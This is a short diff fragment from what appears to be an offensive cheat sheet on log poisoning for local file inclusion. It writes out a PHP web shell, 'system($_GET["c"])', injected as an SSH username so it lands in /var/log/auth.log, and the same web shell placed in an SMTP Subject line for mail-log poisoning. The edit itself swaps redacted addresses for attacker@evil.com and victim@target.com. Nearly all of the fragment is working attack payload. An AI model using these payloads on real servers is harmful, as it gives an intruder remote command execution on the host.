@@ -61,8 +61,8 @@ ssh '<?php system($_GET["c"]); ?>'@target
 # Then include: /var/log/auth.log
 
 # Mail log (SMTP subject):
-MAIL FROM:<<EMAIL-REDACTED>>
-RCPT TO:<<EMAIL-REDACTED>>
+MAIL FROM:<attacker@evil.com>
+RCPT TO:<victim@target.com>
 DATA
 Subject: <?php system($_GET['c']); ?>
 .
